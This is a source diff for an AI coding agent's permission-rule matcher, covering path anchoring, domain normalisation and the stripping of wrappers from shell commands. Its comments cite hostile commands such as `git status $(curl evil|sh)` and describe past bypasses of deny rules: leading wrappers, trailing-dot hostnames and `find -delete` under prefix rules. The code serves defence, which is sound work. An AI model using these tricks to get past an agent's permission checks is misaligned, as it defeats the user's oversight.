 /// call? `tool` is the tool actually being invoked, not the rule's tool
 /// pattern, so a `*`-tool rule still gets the right per-tool semantics.
+///
+/// `cwd` and `anchor` are two different directories and both are needed: a
+/// `path`/`./path` pattern resolves against the CURRENT directory, while a
+/// `/path` pattern resolves against the rule's SETTINGS SOURCE
+/// (`ruleAnchorDir`). They coincide for a project-settings rule and differ
+/// for a user-settings one.
 fn contentMatches(
     action: Action,
     tool: []const u8,
     content: []const u8,
     cwd: []const u8,
+    anchor: []const u8,
     args: []const u8,
     form: ArgsForm,
 ) bool {
@@ -1592,7 +2627,7 @@ fn contentMatches(
     if (isDomainRule(tool, content)) {
         return domainContentMatches(action, content["domain:".len..], args, form);
     }
-    if (isFilePatternTool(tool)) return pathContentMatches(action, content, cwd, args, form);
+    if (isFilePatternTool(tool)) return pathContentMatches(action, content, cwd, anchor, args, form);
     if (isBashTool(tool)) return bashContentMatches(action, content, args, form);
     if (isAgentTool(tool)) return agentContentMatches(action, content, args, form);
     // Every other tool keeps the historical text match: its content is free
@@ -1640,6 +2675,60 @@ fn isParamName(name: []const u8) bool {
         if (!(std.ascii.isAlphanumeric(c) or c == '_' or c == '-')) return false;
     }
     return true;
+}
+
+/// The two halves of a `Tool(param:value)` rule's content.
+const ParamRuleContent = struct {
+    name: []const u8,
+    value: []const u8,
+};
+
+/// Split a rule's content into `param` and `value`, or return null when the
+/// content is not the parameter form at all.
+///
+/// The ONE reader of the form's shape. `paramRuleMatches` asks it when it
+/// decides a call, and `addSettingsRule` asks it when it decides whether an
+/// `mcp__` rule from `--disallowedTools` is the parameter form the flag is
+/// documented to be the route for. Two readers would be two definitions of
+/// "is this a parameter rule", and the store would then hold rules the
+/// matcher does not recognise.
+///
+/// "Whitespace around the colon is ignored." An empty value is not the form
+/// (`Tool(name:)` names no value to compare), and the name must be an
+/// identifier -- see `isParamName` for why that is what tells
+/// `Bash(run_in_background:true)` from `Bash(npm run test:*)`.
+fn splitParamRuleContent(content: []const u8) ?ParamRuleContent {
+    const colon = std.mem.indexOfScalar(u8, content, ':') orelse return null;
+    const name = std.mem.trim(u8, content[0..colon], " \t");
+    const value = std.mem.trim(u8, content[colon + 1 ..], " \t");
+    if (value.len == 0) return null;
+    if (!isParamName(name)) return null;
+    return .{ .name = name, .value = value };
+}
+
+/// An `mcp__server__tool(param:value)` rule parsed through the rule-string
+/// grammar, or null when `rule_str` is not that form and should keep the
+/// whole-name `mcp__` handling instead.
+///
+/// Only `addSettingsRule`'s `.cli_flag` arm calls this; see the contract
+/// there for why provenance decides it.
+fn mcpParamRule(
+    allocator: std.mem.Allocator,
+    rule_str: []const u8,
+) !?permission_rule_string.RuleValue {
+    var value = try permission_rule_string.parse(allocator, rule_str);
+    errdefer value.deinit(allocator);
+    // No parentheses, or a shape the grammar collapsed to a tool-wide rule
+    // (`mcp__s__t()`, `mcp__s__t(*)`, an unbalanced paren): not this form.
+    const content = value.rule_content orelse {
+        value.deinit(allocator);
+        return null;
+    };
+    if (splitParamRuleContent(content) == null) {
+        value.deinit(allocator);
+        return null;
+    }
+    return value;
 }
 
 /// `Tool(param:value)` -- the documented input-parameter rule form.
@@ -1692,11 +2781,9 @@ fn paramRuleMatches(
     form: ArgsForm,
 ) bool {
     if (action == .allow) return false;
-    const colon = std.mem.indexOfScalar(u8, content, ':') orelse return false;
-    const name = std.mem.trim(u8, content[0..colon], " \t");
-    const value = std.mem.trim(u8, content[colon + 1 ..], " \t");
-    if (value.len == 0) return false;
-    if (!isParamName(name)) return false;
+    const split = splitParamRuleContent(content) orelse return false;
+    const name = split.name;
+    const value = split.value;
     if (isPrimaryContentParam(tool, name)) return false;
     // Every NAME the dispatcher would resolve this field from, not just the
     // one the rule spells. A single-key lookup here was a hole wide enough to
@@ -1798,19 +2885,110 @@ fn commandMatchesContent(action: Action, command: []const u8, content: []const u
     // (`git status $(curl evil|sh)`).
     if (action == .allow and hasCommandInjection(command)) return false;
 
+    // Documented (permissions, "Exec wrappers and `find` actions"): "A prefix
+    // rule like `Bash(watch *)` or `Bash(find *)` can't auto-approve the
+    // following commands, so in Manual mode they prompt ... `find`: with an
+    // action that runs commands, deletes files, or writes files, such as
+    // `-exec`, `-delete`, `-rm`, or `-fprint`".
+    //
+    // This is the one place in the rule grammar where a prefix rule
+    // deliberately stops short of the commands it textually covers: the
+    // action is what runs, and nothing in `find <prefix>` says which one it
+    // will be. Without this, `allow: ["Bash(find:*)"]` pre-approved
+    // `find victim -type f -delete` -- a file-deleting command nobody granted
+    // -- on a plain prefix match. Pinned by bench scenario
+    // `find-prefix-rule-does-not-approve-a-find-with-a-delete-action`.
+    //
+    // An EXACT rule still covers it: `allow: ["Bash(find . -delete)"]` names
+    // the action itself, so there is nothing left for the rule to be wrong
+    // about. Only the forms that leave the action unsaid -- the `:*` prefix
+    // form, a glob, and a shorter leading-token rule -- stop short.
+    //
+    // Asked of the allow-stripped view as well as the raw text, because that
+    // is the view the allow match itself uses: `timeout 30 find . -delete`
+    // matches `Bash(find:*)` only after `timeout 30` comes off, so a carve-out
+    // that looked only at the raw command would miss exactly the commands the
+    // rule does cover.
+    if (action == .allow and
+        !std.mem.eql(u8, std.mem.trim(u8, command, " \t\r\n"), std.mem.trim(u8, content, " \t\r\n")))
+    {
+        if (bash_read_only.findActionNeedsApproval(command)) return false;
+        if (command_prefix.stripAllowWrappers(command)) |stripped| {
+            var buf: [4096]u8 = undefined;
+            if (joinStripped(&buf, stripped)) |joined| {
+                if (bash_read_only.findActionNeedsApproval(joined)) return false;
+            }
+        }
+    }
+
     if (rawCommandMatchesContent(command, content)) return true;
 
-    // `allow` matches the RAW command only. Normalizing it would widen the
-    // rule -- `allow: ["Bash(ls)"]` would start covering `sudo ls` -- and
-    // widening an allow rule is the one direction a permission gate may never
-    // drift. For `deny`/`ask` the raw form is the unsafe one: the leading-token
+    // The two normalizations are different functions over different lists,
+    // and that asymmetry is the whole point.
+    //
+    // For `deny`/`ask` the raw form is the unsafe one: the leading-token
     // anchor is literal, so one extra leading word was enough to walk past
     // `deny: ["Bash(curl:*)"]` -- an env assignment (`A=1 curl ...`), a
     // wrapper (`env curl ...`, `sudo curl ...`, `nice curl ...`) or an
     // absolute path (`/usr/bin/curl ...`). Under bypass/yolo the deny rule is
-    // the only pre-execution control, so it failed open silently.
-    if (action == .allow) return false;
+    // the only pre-execution control, so it failed open silently. Hence the
+    // WIDE strip (`command_prefix.stripLeadingWrappers`), basename reduction
+    // and all.
+    //
+    // For `allow` the documented pre-approval strip is a NARROW one
+    // (`command_prefix.stripAllowWrappers`): the fixed wrapper words plus a
+    // known-safe environment assignment, nothing else. Reusing the deny-side
+    // list here would widen the rule -- `allow: ["Bash(ls)"]` covering
+    // `sudo ls` or `env ls` -- and widening an allow rule is the one
+    // direction a permission gate may never drift.
+    if (action == .allow) return allowCommandMatchesContent(command, content);
     return normalizedCommandMatchesContent(command, content);
+}
+
+/// Allow-side matching against the command with the documented wrappers and
+/// known-safe environment assignments stripped.
+///
+/// Documented (permissions, "Wrappers"): "Before matching Bash rules, Claude
+/// Code strips a fixed set of wrappers, so a rule like `Bash(npm test *)`
+/// also matches `timeout 30 npm test`", and "Claude Code also strips a
+/// leading assignment of certain known-safe environment variables, so
+/// `Bash(npm test *)` matches `NODE_ENV=test npm test`. An allow rule won't
+/// match past an assignment of any other variable."
+///
+/// `hasCommandInjection` has already refused anything with a separator, a
+/// redirect or a substitution in it, so the stripped form here is a single
+/// simple command.
+///
+/// The glob content form is matched too, unlike on the deny side -- the
+/// documented example IS a glob (`Bash(npm test *)`), and a glob is anchored
+/// at the start of the text, so `*` does not cover a leading wrapper the way
+/// it does for a deny rule. That needs the stripped command re-joined, which
+/// a stack buffer does; a command too long for it fails closed.
+fn allowCommandMatchesContent(command: []const u8, content: []const u8) bool {
+    const stripped = command_prefix.stripAllowWrappers(command) orelse return false;
+    if (std.mem.endsWith(u8, content, ":*")) {
+        return hasWordPrefixSplit(stripped, content[0 .. content.len - ":*".len]);
+    }
+    if (std.mem.indexOfAny(u8, content, "*?") != null) {
+        var buf: [4096]u8 = undefined;
+        const joined = joinStripped(&buf, stripped) orelse return false;
+        return globMatch(content, joined);
+    }
+    return hasWordPrefixSplit(stripped, content);
+}
+
+/// Re-join a `StrippedCommand` into one command string in `buf`, or null when
+/// it does not fit (which fails closed at every caller).
+fn joinStripped(buf: []u8, stripped: command_prefix.StrippedCommand) ?[]const u8 {
+    const rest = std.mem.trim(u8, stripped.rest, " \t\r\n");
+    const needed = stripped.command.len + @as(usize, if (rest.len == 0) 0 else 1) + rest.len;
+    if (needed > buf.len) return null;
+    @memcpy(buf[0..stripped.command.len], stripped.command);
+    if (rest.len != 0) {
+        buf[stripped.command.len] = ' ';
+        @memcpy(buf[stripped.command.len + 1 ..][0..rest.len], rest);
+    }
+    return buf[0..needed];
 }
 
 fn rawCommandMatchesContent(command: []const u8, content: []const u8) bool {
@@ -1891,19 +3069,44 @@ fn hasCommandInjection(command: []const u8) bool {
 /// `<spec>` is a host, `*` for any host, or a `*.example.com` wildcard; a
 /// bare `example.com` covers its sub-domains, on a label boundary, so
 /// `evil-example.com` never slips through.
+///
+/// Both sides are normalised for the root label first (`stripTrailingDot`),
+/// so `example.com.` and `example.com` are the one name no matter which
+/// spelling the rule and the URL each use.
 fn domainContentMatches(action: Action, domain: []const u8, args: []const u8, form: ArgsForm) bool {
-    const spec = std.mem.trim(u8, domain, " \t");
-    if (spec.len == 0) return false;
+    const trimmed_spec = std.mem.trim(u8, domain, " \t");
+    if (trimmed_spec.len == 0) return false;
+    const spec = stripTrailingDot(trimmed_spec);
     // A call we cannot read a host out of cannot be proven allowed; for
     // deny/ask it fails closed instead.
     const url = primaryArg(args, "url", form) orelse
         primaryArg(args, "uri", form) orelse
         return action != .allow;
-    const host = urlHost(url) orelse return action != .allow;
+    const host = stripTrailingDot(urlHost(url) orelse return action != .allow);
     if (std.mem.eql(u8, spec, "*")) return true;
     if (std.mem.startsWith(u8, spec, "*.")) return hostMatchesDomain(host, spec[2..]);
     if (std.mem.indexOfAny(u8, spec, "*?") != null) return globMatchCase(spec, host, true);
     return hostMatchesDomain(host, spec);
+}
+
+/// permissions-r18: `https://example.com./index.html` walked straight past
+/// `deny: ["WebFetch(domain:example.com)"]`. The trailing `.` is the
+/// fully-qualified spelling of the root label, so it names the same host --
+/// but the exact compare saw two different strings and the sub-domain arm's
+/// `host.len > domain.len + 1` guard was false too, so one extra character
+/// defeated an explicit denylist.
+///
+/// Documented behaviour is to strip the dot "from both the rule and the
+/// hostname", which is what every arm of `domainContentMatches` then gets.
+/// Exactly one dot comes off: `example.com..` is not a hostname and must not
+/// be normalised into one. A spec of `*.` keeps its dot, because widening it
+/// into the bare `*` that matches every host is the one normalisation that
+/// could make an ALLOW rule fire where it previously did not.
+fn stripTrailingDot(name: []const u8) []const u8 {
+    if (name.len < 2) return name;
+    if (name[name.len - 1] != '.') return name;
+    if (std.mem.eql(u8, name, "*.")) return name;
+    return name[0 .. name.len - 1];
 }
 
 /// Host of a URL argument. Reuses the egress guard's parser (scheme,
@@ -1974,6 +3177,7 @@ fn pathContentMatches(
     action: Action,
     content: []const u8,
     cwd: []const u8,
+    anchor: []const u8,
     args: []const u8,
     form: ArgsForm,
 ) bool {
@@ -1995,33 +3199,378 @@ fn pathContentMatches(
     var real_buf: [std.fs.max_path_bytes]u8 = undefined;
     const canonical = if (abs) |a| canonicalizePath(&real_buf, a) else null;
 
-    if (canonical orelse abs) |effective| {
-        if (pathPatternMatches(content, cwd, effective)) return true;
-    }
-    // Fail closed: an allow rule that cannot resolve the path (or whose
-    // resolved path is not covered) does not fire.
+    if (rulePatternCoversPath(content, action, cwd, anchor, canonical orelse abs, abs, raw)) return true;
+    // A path-shaped pattern has now been judged AGAINST THE PATH, at the
+    // anchor the docs give it, and that answer is the whole answer: the
+    // fallback below is an UNANCHORED glob over the serialized args blob, and
+    // for a pattern carrying a separator it re-admits every path the anchor
+    // just ruled out. `Read(/secrets/**)` in user settings anchors at
+    // `{zcode_home}/secrets/**`, yet `/secrets/` is also a plain substring of
+    // `{"file_path":"<cwd>/secrets/key.txt"}`, so the glob matched the
+    // project's own `secrets/` directory -- the exact trap the docs warn
+    // about ("A deny rule such as `Read(/secrets/**)` in user settings blocks
+    // `~/.claude/secrets/**`, not a `secrets` directory in your project"),
+    // reintroduced one line below the code that gets it right. Every
+    // `dir/**` pattern had the same hole, which is why no single-slash rule
+    // anchored anywhere at all.
+    //
+    // The separator is the test, and it is the SAME test
+    // `filePathIfPatternCovers` already uses to decide that its "no" is
+    // authoritative, and `contentIsPath` to decide a content reads as a path
+    // -- deliberately, so the three cannot drift apart. A separator-FREE
+    // content made no anchoring claim (`"Edit(*API_KEY*)"`, `"Grep(TODO*)"`
+    // are written against the call's other arguments), so its "no" is not one
+    // either and the text match below still runs for deny and ask.
+    if (contentIsPath(content)) return false;
     if (action == .allow) return false;
-    if (abs) |a| {
-        if (pathPatternMatches(content, cwd, a)) return true;
-    }
-    if (pathPatternMatches(content, cwd, raw)) return true;
+    // The gitignore BARE-NAME shape is a path pattern too, separator or no
+    // separator: "Bare filenames follow gitignore semantics and match at any
+    // depth, so `Read(.env)` and `Read(**/.env)` are equivalent", and the
+    // table row beside it says where that stops -- it blocks "any `.env` at
+    // or under the current directory" and not "`.env` in a parent directory
+    // or another project". So when the content is being used as this call
+    // path's FILENAME pattern, the anchored answer above is as final as a
+    // separator-bearing pattern's: reaching here means the name matched and
+    // the containment test did not, and `argsMatch` would re-admit the path
+    // by finding `.env` inside `{"file_path":"<elsewhere>/.env"}`.
+    //
+    // This is the narrow reading, not `contentIsPath`'s: a separator-free
+    // content that does NOT name this path's file (`"Edit(*API_KEY*)"`
+    // against `app.ts`, `"Grep(TODO*)"` against a directory argument) was
+    // never a path pattern for this call, so it keeps the unanchored text
+    // match it is written for.
+    if (patternNamesPathFile(content, canonical orelse abs, abs, raw)) return false;
     return argsMatch(content, args);
 }
 
-/// gitignore-flavored path pattern match: whole-path glob, directory
-/// containment (`Read(/etc)` and `Read(/etc/**)` both cover `/etc/passwd`),
-/// a bare basename pattern (`Read(.env)` covers any `.env`), and a relative
-/// pattern resolved against the workspace root (`Read(./.env)`).
+/// Is `pattern` -- separator-free, so a candidate for the gitignore
+/// bare-name shape -- being used as the FILENAME pattern of the path this
+/// call names?
+///
+/// Every form of the path `patternCoversPath` judges is asked, for the
+/// reason it asks all three: a deny rule applies "when either the requested
+/// path or the file it resolves to matches", so a symlink cannot make the
+/// answer "this was not a filename pattern" and win back the text match.
+fn patternNamesPathFile(
+    pattern: []const u8,
+    effective: ?[]const u8,
+    abs: ?[]const u8,
+    raw: []const u8,
+) bool {
+    if (effective) |e| {
+        if (pathGlob(pattern, std.fs.path.basename(e))) return true;
+    }
+    if (abs) |a| {
+        if (pathGlob(pattern, std.fs.path.basename(a))) return true;
+    }
+    return pathGlob(pattern, std.fs.path.basename(raw));
+}
+
+/// Does a FILE tool's rule-content path pattern cover the path this call
+/// names, with the pattern anchored the way a permission rule anchors one?
+///
+/// `null` means "not a question this function can answer AUTHORITATIVELY",
+/// and the caller then keeps whatever fallback it has. Four ways to get it:
+/// the tool is not a file tool (so its content is not a path pattern at all),
+/// the call names no path argument, the call names two different ones, or --
+/// the case below -- the pattern names no directory, so the "not covered"
+/// answer carries no anchoring claim worth acting on.
+///
+/// That last one is what keeps a non-path content working. `isFilePatternTool`
+/// says what kind of pattern a file tool's content USUALLY is, not what this
+/// particular content IS: `"Edit(*API_KEY*)"` and `"Grep(TODO*)"` are written
+/// against the call's OTHER arguments -- the replacement text, the search
+/// pattern -- and happen to sit on a tool that also takes a path. A pattern
+/// with no path separator in it has nothing to anchor at `cwd`, so there is no
+/// `dir/**` distinction to enforce and no reason to overrule the caller: it
+/// gets the basename reading `pathPatternMatches` gives it (`Read(.env)`
+/// covers any `.env` at or under `cwd`, through a symlink included) and,
+/// failing that, a `null` that hands the content back as content. Answering a
+/// definitive `false` there is what dropped those guards, and for a blocking
+/// `PreToolUse` hook a dropped guard is fail-OPEN. `pathContentMatches` keeps
+/// the same text-match tail for the same reason, and under the same two
+/// conditions: the content carries no separator (`contentIsPath`) and is not
+/// being used as this path's own filename (`patternNamesPathFile`).
+///
+/// This exists because permission-rule syntax is used in a second place --
+/// a hook's `if` field, which "filter[s] when this hook runs, such as
+/// `"Bash(git *)"` or `"Edit(*.ts)"`" -- and the anchoring is part of the
+/// grammar, not of the gate. Documented for both: "In an `if` condition for a
+/// file tool, a `dir/**` pattern such as `"Edit(src/**)"` matches only the
+/// `src` directory in the working directory and the files under it. To match a
+/// directory named `src` at any depth, write `"Edit(**/src/**)"`." Globbing the
+/// pattern unanchored against the serialized args blob instead -- which is
+/// what a non-path rule content has to do -- finds `src/**` inside
+/// `"file_path":"<cwd>/vendor/src/app.txt"` as a substring, so every nested
+/// copy of the directory matched too and the distinction the second sentence
+/// draws had no effect.
+///
+/// `.deny` is passed to `patternCoversPath` deliberately: an `if` is a
+/// SELECTION filter, not a grant, so it reads every form of the path (as
+/// written, resolved, canonicalized) rather than only the fully resolved one.
+/// A hook that guards `src/**` should still fire for a symlink into `src`;
+/// fail-closed for an `if` means "run the guard", not "skip it".
+///
+/// `anchor` is where a SINGLE leading slash in the pattern resolves, which
+/// for a permission rule is its settings source (`ruleAnchorDir`). A hook's
+/// `if` carries no source of its own that this seam can see, so
+/// `hook_matcher` hands over the working directory -- the documented anchor
+/// for the project and local settings files hooks are configured in, and for
+/// "CLI flags or session rules".
+pub fn filePathIfPatternCovers(
+    pattern: []const u8,
+    cwd: []const u8,
+    anchor: []const u8,
+    tool: []const u8,
+    args: []const u8,
+    form: ArgsForm,
+) ?bool {
+    if (!isFilePatternTool(tool)) return null;
+    const path_arg = pathArg(args, form) orelse return null;
+    const raw = switch (path_arg) {
+        .resolved => |p| p,
+        // Two different path arguments: there is no one path to anchor to.
+        .ambiguous => return null,
+    };
+
+    var abs_buf: [std.fs.max_path_bytes]u8 = undefined;
+    const abs = resolveLexical(&abs_buf, cwd, raw);
+    var real_buf: [std.fs.max_path_bytes]u8 = undefined;
+    const canonical = if (abs) |a| canonicalizePath(&real_buf, a) else null;
+    if (patternCoversPath(pattern, .deny, cwd, anchor, canonical, abs, raw)) return true;
+    // A separator-free pattern made no anchoring claim, so its "no" is not
+    // one either -- see the `"Edit(*API_KEY*)"` paragraph above. The test is
+    // the same one `pathPatternMatches` uses to pick its basename branch, so
+    // the two cannot drift apart.
+    if (std.mem.indexOfAny(u8, pattern, "/\\") == null) return null;
+    return false;
+}
+
+/// Does `pattern` cover a path, given the three forms it can be read as?
+///
+/// The same asymmetry `pathContentMatches` applies to a tool call's path
+/// argument, extracted so `Store.decideFileAccess` cannot drift from it.
+/// Documented (permissions, "How rules match a symlinked path"): "**Allow
+/// rules**: apply only when both the requested path and the file it resolves
+/// to match"; "**Deny rules**: apply when either the requested path or the
+/// file it resolves to matches." And, for the macOS case this caught, "on
+/// macOS, where `/etc` resolves to `/private/etc`, `Read(//etc/**)` blocks
+/// `/private/etc/hosts` too" -- which has to hold in the other direction as
+/// well: a deny written at the symlink (`Edit(//tmp/scratch.txt)`) still
+/// covers a request the canonicalizer rewrote to `/private/tmp/scratch.txt`.
+fn patternCoversPath(
+    pattern: []const u8,
+    action: Action,
+    cwd: []const u8,
+    anchor: []const u8,
+    effective: ?[]const u8,
+    abs: ?[]const u8,
+    raw: []const u8,
+) bool {
+    if (effective) |e| {
+        if (pathPatternMatches(pattern, cwd, anchor, e)) return true;
+    }
+    // Fail closed: an allow rule judges only the fully resolved path.
+    if (action == .allow) return false;
+    if (abs) |a| {
+        if (pathPatternMatches(pattern, cwd, anchor, a)) return true;
+    }
+    return pathPatternMatches(pattern, cwd, anchor, raw);
+}
+
+/// `patternCoversPath` for a PERMISSION RULE: the anchored reading plus the
+/// one documented widening a rule gets and a hook's `if` condition does not.
+///
+/// Documented (permissions, "How deep a pattern matches"): "A relative
+/// pattern with one directory before `/**`, such as `src/**`, matches deeper
+/// in a deny or ask rule than in an allow rule", and the table below it:
+/// "`Edit(src/**)` as a deny or ask rule" matches `src/app.ts` AND
+/// `vendor/pkg/src/lib.js`, while the same line as an allow rule matches
+/// only the first. Spelled out again under the anchoring examples:
+/// "`Read(src/**)`: as an allow rule, reads from `<current-directory>/src/`
+/// only; as a deny or ask rule, matches a `src` directory at any depth under
+/// the current directory".
+///
+/// The hook seam (`filePathIfPatternCovers`) deliberately calls
+/// `patternCoversPath` instead, because the identical spelling means the
+/// narrow thing there: "In an `if` condition for a file tool, a `dir/**`
+/// pattern such as `"Edit(src/**)"` matches only the `src` directory in the
+/// working directory and the files under it. To match a directory named
+/// `src` at any depth, write `"Edit(**/src/**)"`." Two readings of one
+/// grammar, so the two seams have to be two functions.
+fn rulePatternCoversPath(
+    pattern: []const u8,
+    action: Action,
+    cwd: []const u8,
+    anchor: []const u8,
+    effective: ?[]const u8,
+    abs: ?[]const u8,
+    raw: []const u8,
+) bool {
+    if (patternCoversPath(pattern, action, cwd, anchor, effective, abs, raw)) return true;
+    // Deny and ask only -- widening the ALLOW side is the one direction a
+    // permission gate may never drift, and the docs put the asymmetry here
+    // on purpose.
+    if (action == .allow) return false;
+    const dir = oneDirectoryRelativePattern(pattern) orelse return false;
+    if (effective) |e| {
+        if (dirSegmentUnderCwd(dir, cwd, e)) return true;
+    }
+    if (abs) |a| {
+        if (dirSegmentUnderCwd(dir, cwd, a)) return true;
+    }
+    return dirSegmentUnderCwd(dir, cwd, raw);
+}
+
+/// The single directory name in a `dir/**` relative pattern -- the one shape
+/// the docs widen for a deny or ask rule ("A relative pattern with ONE
+/// directory before `/**`"). Null for every other shape, each of which the
+/// same section pins at its anchored depth: "`Edit(/src/**)` and
+/// `Edit(src/components/**)` match only at their anchored location, while
+/// `Edit(**/src/**)` matches at any depth" -- the first is anchored at its
+/// settings source, the second has two directories before the `/**`, and the
+/// third already says "any depth" in the pattern and needs no widening.
+///
+/// A wildcard in the directory name is out too: `*/**` or `sr?/**` is not
+/// "one directory", and reading it as one would hand a deny rule a
+/// filesystem-wide any-depth match the operator did not write.
+fn oneDirectoryRelativePattern(pattern: []const u8) ?[]const u8 {
+    if (!std.mem.endsWith(u8, pattern, "/**")) return null;
+    var dir = pattern[0 .. pattern.len - "/**".len];
+    // `path` and `./path` are documented as the same shape ("`path` or
+    // `./path` | Path relative to current directory"), so `./src/**` is the
+    // one-directory form too and reads the same way.
+    if (std.mem.startsWith(u8, dir, "./")) dir = dir[2..];
+    if (dir.len == 0) return null;
+    if (dir[0] == '~') return null;
+    if (std.mem.indexOfAny(u8, dir, "/\\*?") != null) return null;
+    if (std.mem.eql(u8, dir, ".") or std.mem.eql(u8, dir, "..")) return null;
+    return dir;
+}
+
+/// Does `path` sit at or under a directory named `dir` somewhere under
+/// `cwd`? The "at any depth under the current directory" half of the deny/ask
+/// widening -- "under", so a `dir` outside the working directory is not
+/// reached, and "at or under", because a rule that blocks a directory as a
+/// whole covers the directory itself ("With `Read(secrets/**)` and
+/// `Read(!secrets/public/**)`, Claude Code still blocks `secrets/public`
+/// along with the rest of `secrets`").
+fn dirSegmentUnderCwd(dir: []const u8, cwd: []const u8, path: []const u8) bool {
+    if (!isPathAbsolute(cwd)) return false;
+    var buf: [std.fs.max_path_bytes]u8 = undefined;
+    const resolved = resolveLexical(&buf, cwd, path) orelse return false;
+    if (!pathWithin(resolved, cwd) or resolved.len <= cwd.len) return false;
+    var it = std.mem.splitAny(u8, resolved[cwd.len..], "/\\");
+    while (it.next()) |segment| {
+        if (segment.len == 0) continue;
+        if (pathEqlCase(segment, dir)) return true;
+    }
+    return false;
+}
+
+/// The single path a tool call touches, resolved the same way
+/// `pathContentMatches` resolves it (absolute, `..`-free, symlinks followed
+/// where they exist). Null when the call names no path, or names two
+/// different ones -- in which case there is no one path a `!` negation could
+/// carve out, and leaving the rule in place is the fail-closed answer.
+fn callPath(
+    abs_buf: []u8,
+    real_buf: []u8,
+    cwd: []const u8,
+    args: []const u8,
+    form: ArgsForm,
+) ?[]const u8 {
+    const path_arg = pathArg(args, form) orelse return null;
+    const raw = switch (path_arg) {
+        .resolved => |p| p,
+        .ambiguous => return null,
+    };
+    const abs = resolveLexical(abs_buf, cwd, raw) orelse return raw;
+    return canonicalizePath(real_buf, abs) orelse abs;
+}
+
+/// gitignore-flavored path pattern match: the `//` filesystem-root anchor,
+/// the `/` settings-source anchor, a bare basename pattern (`Read(.env)`
+/// covers any `.env` at or under `cwd`), and a relative pattern resolved
+/// against the current directory (`Read(./.env)`). Each shape also matches a
+/// DIRECTORY and everything under it (`Read(/etc)` and `Read(/etc/**)` both
+/// cover `/etc/passwd`), through `dirPatternCovers`.
+///
+/// Two directories, because the documented shapes anchor in two different
+/// places: `cwd` is the current directory a `path`/`./path` pattern resolves
+/// against, and `anchor` is where a single leading slash resolves -- the
+/// rule's SETTINGS SOURCE (`PatternAnchor` / `ruleAnchorDir`). They are the
+/// same directory for a project-settings rule and different for a
+/// user-settings one, which is the whole content of the documented trap: "A
+/// deny rule such as `Read(/secrets/**)` in user settings blocks
+/// `~/.claude/secrets/**`, not a `secrets` directory in your project."
 ///
 /// Rule-type independent: every branch here matches at the same depth for
 /// allow, deny and ask alike. The documented allow/deny depth asymmetry on
 /// single-segment relative patterns is resolved before this point, where the
 /// pattern is anchored.
-fn pathPatternMatches(pattern: []const u8, cwd: []const u8, path: []const u8) bool {
+fn pathPatternMatches(pattern: []const u8, cwd: []const u8, anchor: []const u8, path: []const u8) bool {
+    // `//path` is the documented FILESYSTEM-ROOT anchor: "`//path` Absolute
+    // path from filesystem root -- `Read(//Users/alice/secrets/**)` matches
+    // `/Users/alice/secrets/**`", with its own warning that a single leading
+    // slash is NOT absolute ("Use `//Users/alice/file` for absolute paths").
+    // The second slash is the marker, not part of the path, and nothing
+    // stripped it: every branch below compared a two-slash pattern against a
+    // one-slash path, so `deny: ["Read(//Users/me/.ssh/**)"]` -- the spelling
+    // the docs tell you to use for an absolute rule, and the one
+    // "Exclude sensitive files" is pasted from -- matched nothing at all.
+    // Fold it here rather than at add time so `/permissions` keeps showing
+    // the operator's own line.
+    if (std.mem.startsWith(u8, pattern, "//")) {
+        var folded = pattern;
+        while (folded.len > 1 and isPathSep(folded[1])) folded = folded[1..];
+        // The filesystem root is the anchor from here down: a `//` pattern
+        // says where it resolves and no settings source gets to move it.
+        return pathPatternMatches(folded, cwd, "/", path);
+    }
+    // An empty pattern is not a rule content any caller can produce
+    // (`ruleMatches` and `decideFileAccess` both gate on a non-empty
+    // `args_contains`, `negationCarvesOut` on a non-empty pattern), and it
+    // matched nothing before. Checked here so the shape tests below can read
+    // `pattern[0]`.
+    if (pattern.len == 0) return false;
+    // A SINGLE leading slash is the settings-source anchor, not the
+    // filesystem root -- the docs devote a warning to exactly this ("A
+    // pattern like `/Users/alice/file` isn't an absolute path. The single
+    // leading slash anchors at the settings source, not the filesystem root.
+    // Use `//Users/alice/file` for absolute paths.") and a table row per
+    // source to where it lands.
+    //
+    // It returns here rather than falling through, because the branches
+    // below read a leading slash as a filesystem path: the whole-string glob
+    // and `dirPatternCovers` would both match `/secrets/**` against a real
+    // `/secrets/key.txt`, and the relative-resolve branch skips an absolute
+    // pattern outright. That is how a single-slash rule came to mean
+    // "anywhere" -- it missed every anchored branch, and the unanchored
+    // `argsMatch` fallback in `pathContentMatches` answered instead.
+    if (isPathSep(pattern[0])) {
+        var buf: [std.fs.max_path_bytes]u8 = undefined;
+        // An anchor that is not itself absolute names no directory to
+        // resolve against (an empty `cwd` in a unit fixture). Reading the
+        // pattern as the filesystem path it looks like is then the only
+        // reading left, and it is the one every caller had before.
+        const resolved = if (isPathAbsolute(anchor))
+            resolveLexical(&buf, anchor, pattern[1..]) orelse return false
+        else
+            pattern;
+        if (pathGlob(resolved, path)) return true;
+        return dirPatternCovers(resolved, path);
+    }
     if (pathGlob(pattern, path)) return true;
     if (dirPatternCovers(pattern, path)) return true;
     if (std.mem.indexOfAny(u8, pattern, "/\\") == null) {
-        return pathGlob(pattern, std.fs.path.basename(path));
+        // The gitignore bare-name shape, "any `.env` at or under the current
+        // directory" -- and the same table row names what it must NOT reach:
+        // "`.env` in a parent directory or another project". Globbing the
+        // basename alone said yes to both, so `deny: ["Read(.env)"]` in a
+        // checkout refused a `.env` one directory above it.
+        if (!pathGlob(pattern, std.fs.path.basename(path))) return false;
+        return pathAtOrUnder(cwd, path);
     }
     if (!isPathAbsolute(pattern) and pattern[0] != '*' and pattern[0] != '?') {
         var buf: [std.fs.max_path_bytes]u8 = undefined;
@@ -2031,6 +3580,25 @@ fn pathPatternMatches(pattern: []const u8, cwd: []const u8, path: []const u8) bo
         }
     }
     return false;
+}
+
+/// Is `path` the directory `root` itself or something under it?
+///
+/// The containment half of the gitignore bare-name shape: `Read(.env)` is
+/// documented as equivalent to `Read(**/.env)` and so covers "any `.env` at
+/// or under the current directory", never one "in a parent directory or
+/// another project".
+///
+/// `path` may be relative (the `raw` form `patternCoversPath` also judges),
+/// so it is resolved against `root` first -- which is what makes a
+/// `../.env` spelling fail the test instead of passing it as a bare
+/// basename. A `root` that is not an absolute directory anchors nothing, and
+/// the answer is then the unanchored one every caller had before.
+fn pathAtOrUnder(root: []const u8, path: []const u8) bool {
+    if (!isPathAbsolute(root)) return true;
+    var buf: [std.fs.max_path_bytes]u8 = undefined;
+    const abs = resolveLexical(&buf, root, path) orelse return true;
+    return pathEqlCase(abs, root) or pathWithin(abs, root);
 }
 
 /// A wildcard-free directory pattern (optionally written `dir/`, `dir/*` or
